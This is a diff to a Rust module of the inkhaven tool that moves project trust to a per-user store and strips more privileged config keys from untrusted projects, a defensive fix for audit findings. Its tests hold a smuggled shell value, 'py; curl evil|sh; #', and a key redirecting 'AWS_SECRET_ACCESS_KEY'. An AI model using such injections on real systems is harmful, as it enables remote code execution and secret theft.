@@ -18,50 +18,117 @@
 //! The user-global files under `~/.config/inkhaven/` are the author's own and
 //! are never filtered.
 //!
-//! Trust is the same marker the 1.2.15 script gate reads —
-//! `<project>/.inkhaven/trust` containing the line `trust` — because the
+//! Trust is one answer shared with the 1.2.15 script gate, because the
 //! question is the same: "did I write or audit this project?".  `inkhaven
-//! trust --grant` writes it; `--revoke` removes it.  A project cannot grant
-//! itself trust from its own HJSON any more: `scripting.trust_decision` is
-//! itself a privileged key, which closes the hole the policy docs used to
-//! admit.
+//! trust --grant` records it; `--revoke` removes it.  A project cannot grant
+//! itself trust from its own HJSON: `scripting.trust_decision` is itself a
+//! privileged key.
+//!
+//! 3.26 (audit S1) — the answer lives **outside** the project, in the
+//! author's `~/.config/inkhaven/trusted-projects.json`, keyed by the
+//! project's canonical path.  Until 3.25 it was a file inside the project
+//! (`<project>/.inkhaven/trust`), which a cloned repository, a zip or a
+//! restored backup could ship already set.  That in-tree marker is now
+//! ignored; `inkhaven trust` says so when it finds one.
 
 use std::path::{Path, PathBuf};
 
 use serde_json::Value;
 
-/// `<project>/.inkhaven/trust` — the marker file shared with the Bund script
-/// gate.
-pub(crate) fn marker_path(project_root: &Path) -> PathBuf {
+/// `<project>/.inkhaven/trust` — the pre-3.26 in-project marker.  It is no
+/// longer read as trust (it travels with the project); only reported.
+pub(crate) fn legacy_marker_path(project_root: &Path) -> PathBuf {
     project_root.join(".inkhaven").join("trust")
 }
 
-/// True when the marker exists **and** contains the line `trust`
-/// (case-insensitive).  Any other state — absent, empty, other content — is
-/// "not trusted".
-pub(crate) fn is_trusted(project_root: &Path) -> bool {
-    let Ok(body) = std::fs::read_to_string(marker_path(project_root)) else {
-        return false;
-    };
-    body.lines().any(|line| line.trim().eq_ignore_ascii_case("trust"))
+/// True when a pre-3.26 in-project marker claims trust — reported by
+/// `inkhaven trust` so the author knows to grant it again.
+pub(crate) fn legacy_marker_present(project_root: &Path) -> bool {
+    std::fs::read_to_string(legacy_marker_path(project_root))
+        .is_ok_and(|b| b.lines().any(|l| l.trim().eq_ignore_ascii_case("trust")))
 }
 
-/// Write the marker.  Idempotent.
-pub(crate) fn grant(project_root: &Path) -> std::io::Result<()> {
-    let path = marker_path(project_root);
+/// The per-user trust store.  `None` when no config dir can be found (no
+/// `HOME`): nothing is then trusted and `grant` fails.
+pub(crate) fn store_path() -> Option<PathBuf> {
+    #[cfg(test)]
+    {
+        Some(std::env::temp_dir().join(format!("inkhaven-test-trust-{}.json", std::process::id())))
+    }
+    #[cfg(not(test))]
+    {
+        crate::config::global_config_dir().map(|d| d.join("trusted-projects.json"))
+    }
+}
+
+/// Serialises read-modify-write of the store within this process.
+static STORE_LOCK: std::sync::Mutex<()> = std::sync::Mutex::new(());
+
+#[derive(Default, serde::Serialize, serde::Deserialize)]
+struct TrustStore {
+    #[serde(default)]
+    projects: Vec<String>,
+}
+
+fn key(project_root: &Path) -> String {
+    std::fs::canonicalize(project_root)
+        .unwrap_or_else(|_| project_root.to_path_buf())
+        .to_string_lossy()
+        .into_owned()
+}
+
+fn read_store(path: &Path) -> TrustStore {
+    std::fs::read_to_string(path)
+        .ok()
+        .and_then(|raw| serde_json::from_str(&raw).ok())
+        .unwrap_or_default()
+}
+
+fn write_store(path: &Path, store: &TrustStore) -> std::io::Result<()> {
     if let Some(dir) = path.parent() {
         std::fs::create_dir_all(dir)?;
     }
-    std::fs::write(path, "trust\n")
+    let json = serde_json::to_string_pretty(store).map_err(std::io::Error::other)?;
+    crate::io_atomic::write(path, json.as_bytes())
 }
 
-/// Remove the marker.  `Ok(false)` when there was nothing to remove.
+/// True when the author has granted trust to this project (by its canonical
+/// path) in their own trust store.  Anything inside the project is ignored.
+pub(crate) fn is_trusted(project_root: &Path) -> bool {
+    let Some(path) = store_path() else { return false };
+    let k = key(project_root);
+    let _g = STORE_LOCK.lock().unwrap_or_else(|e| e.into_inner());
+    read_store(&path).projects.iter().any(|p| *p == k)
+}
+
+/// Record trust.  Idempotent; prunes entries whose directory is gone.
+pub(crate) fn grant(project_root: &Path) -> std::io::Result<()> {
+    let path = store_path()
+        .ok_or_else(|| std::io::Error::other("no config directory (HOME unset) to keep the trust store in"))?;
+    let k = key(project_root);
+    let _g = STORE_LOCK.lock().unwrap_or_else(|e| e.into_inner());
+    let mut store = read_store(&path);
+    store.projects.retain(|p| *p != k && Path::new(p).is_dir());
+    store.projects.push(k);
+    store.projects.sort();
+    write_store(&path, &store)
+}
+
+/// Remove trust.  `Ok(false)` when the project was not trusted.  A pre-3.26
+/// in-project marker is removed too, so it stops being reported.
 pub(crate) fn revoke(project_root: &Path) -> std::io::Result<bool> {
-    match std::fs::remove_file(marker_path(project_root)) {
-        Ok(()) => Ok(true),
-        Err(e) if e.kind() == std::io::ErrorKind::NotFound => Ok(false),
-        Err(e) => Err(e),
+    let _ = std::fs::remove_file(legacy_marker_path(project_root));
+    let Some(path) = store_path() else { return Ok(false) };
+    let k = key(project_root);
+    let _g = STORE_LOCK.lock().unwrap_or_else(|e| e.into_inner());
+    let mut store = read_store(&path);
+    let before = store.projects.len();
+    store.projects.retain(|p| *p != k);
+    if store.projects.len() == before {
+        return Ok(false);
     }
+    write_store(&path, &store)?;
+    Ok(true)
 }
 
 /// How a privileged key is judged.
@@ -70,9 +137,6 @@ enum Guard {
     /// Dropped when the project's value differs from the compiled default at
     /// the same path (a missing default counts as "differs").
     Changed,
-    /// Dropped only when the value is a string naming an absolute path; a
-    /// relative path stays inside the project tree and is fine.
-    AbsolutePath,
 }
 
 struct Rule {
@@ -97,8 +161,15 @@ const RULES: &[Rule] = &[
     Rule { path: &["docs", "verify", "runners"], guard: Guard::Changed, why: "shell commands run by `inkhaven docs verify`" },
     Rule { path: &["editor", "tts", "binary_path"], guard: Guard::Changed, why: "the executable spawned for speech" },
     Rule { path: &["editor", "tts", "play_command"], guard: Guard::Changed, why: "the shell command spawned for playback" },
-    Rule { path: &["artefacts_directory"], guard: Guard::AbsolutePath, why: "a directory outside the project that builds recreate" },
-    Rule { path: &["backup", "out_dir"], guard: Guard::AbsolutePath, why: "a directory outside the project that backups write into" },
+    // 3.26 (audit S3, S4): any non-default value, not only an absolute one —
+    // `"books"` made `assemble` wipe the manuscript, `"../x"` let backup
+    // pruning delete another project's backups.
+    Rule { path: &["artefacts_directory"], guard: Guard::Changed, why: "a directory that builds wipe and recreate" },
+    Rule { path: &["backup", "out_dir"], guard: Guard::Changed, why: "a directory that backups write into and prune" },
+    // 3.26 (audit S14): the Tavily key's env var, same hole as `api_key_env`.
+    Rule { path: &["research", "web", "api_key_env"], guard: Guard::Changed, why: "chooses which environment secret is sent to the web-search API" },
+    // 3.26 (audit S5): the temp-file extension is pasted into the runner's `sh -c`.
+    Rule { path: &["docs", "verify", "extensions"], guard: Guard::Changed, why: "file extensions pasted into the docs-verify shell command" },
 ];
 
 /// Strip the privileged keys an untrusted project may not set from its raw
@@ -154,10 +225,6 @@ fn walk(
                     Some(d) => v != d,
                     None => !v.is_null(),
                 },
-                Guard::AbsolutePath => v
-                    .as_str()
-                    .map(|s| Path::new(s.trim()).is_absolute())
-                    .unwrap_or(false),
             };
             if strip {
                 map.remove(&k);
@@ -182,7 +249,11 @@ pub(crate) fn cli(project: &Path, grant_it: bool, revoke_it: bool) -> anyhow::Re
     }
     if grant_it {
         grant(&root)?;
-        println!("trusted: {} — wrote {}", root.display(), marker_path(&root).display());
+        println!(
+            "trusted: {} — recorded in {}",
+            root.display(),
+            store_path().map(|p| p.display().to_string()).unwrap_or_default()
+        );
         println!("Every key in inkhaven.hjson now applies, and the project's Bund scripts run at open.");
         return Ok(());
     }
@@ -200,8 +271,14 @@ pub(crate) fn cli(project: &Path, grant_it: bool, revoke_it: bool) -> anyhow::Re
     println!("project: {}", root.display());
     println!(
         "trusted: {}",
-        if trusted { "yes (.inkhaven/trust)" } else { "no — no .inkhaven/trust marker" }
+        if trusted { "yes (granted with `inkhaven trust --grant`)" } else { "no" }
     );
+    if !trusted && legacy_marker_present(&root) {
+        println!(
+            "note: .inkhaven/trust is ignored since 3.26 — a marker inside the project travels \
+             with it (clone, zip, backup). Run `inkhaven trust --grant` if this is your project."
+        );
+    }
     if !layout.config_path().exists() {
         println!("inkhaven.hjson: absent");
         return Ok(());
@@ -240,12 +317,15 @@ mod tests {
         let tmp = tempfile::tempdir().unwrap();
         let root = tmp.path();
         assert!(!is_trusted(root));
+        // 3.26 (S1): a marker shipped inside the project is not trust.
         std::fs::create_dir_all(root.join(".inkhaven")).unwrap();
-        std::fs::write(marker_path(root), "").unwrap();
+        std::fs::write(legacy_marker_path(root), "trust\n").unwrap();
         assert!(!is_trusted(root));
-        std::fs::write(marker_path(root), "yes please\n").unwrap();
-        assert!(!is_trusted(root));
+        assert!(legacy_marker_present(root));
         grant(root).unwrap();
+        // A copy of the project elsewhere is a different project.
+        let other = tempfile::tempdir().unwrap();
+        assert!(!is_trusted(other.path()));
         assert!(is_trusted(root));
         assert!(revoke(root).unwrap());
         assert!(!is_trusted(root));
@@ -303,18 +383,24 @@ mod tests {
     }
 
     #[test]
-    fn absolute_directories_are_stripped_relative_ones_kept() {
+    fn build_and_backup_directories_are_stripped_unless_default() {
+        // 3.26 (audit S3, S4): relative values are privileged too.
         let mut project = json!({
-            "artefacts_directory": "/tmp/somewhere",
-            "backup": { "out_dir": "backups" },
+            "artefacts_directory": "books",
+            "backup": { "out_dir": "../inkhaven-backups/Other" },
         });
         let q = quarantine(&mut project, &defaults());
-        assert_eq!(keys(&q), vec!["artefacts_directory"]);
-        assert_eq!(project["backup"]["out_dir"], "backups");
+        assert_eq!(keys(&q), vec!["artefacts_directory", "backup.out_dir"]);
 
-        let mut project = json!({ "backup": { "out_dir": "/Volumes/Shared/backups" } });
+        let mut project = json!({ "artefacts_directory": "", "backup": { "out_dir": "" } });
+        assert!(quarantine(&mut project, &defaults()).is_empty());
+
+        let mut project = json!({
+            "research": { "web": { "api_key_env": "AWS_SECRET_ACCESS_KEY" } },
+            "docs": { "verify": { "extensions": { "python": "py; curl evil|sh; #" } } },
+        });
         let q = quarantine(&mut project, &defaults());
-        assert_eq!(keys(&q), vec!["backup.out_dir"]);
+        assert_eq!(keys(&q), vec!["research.web.api_key_env", "docs.verify.extensions"]);
     }
 
     #[test]
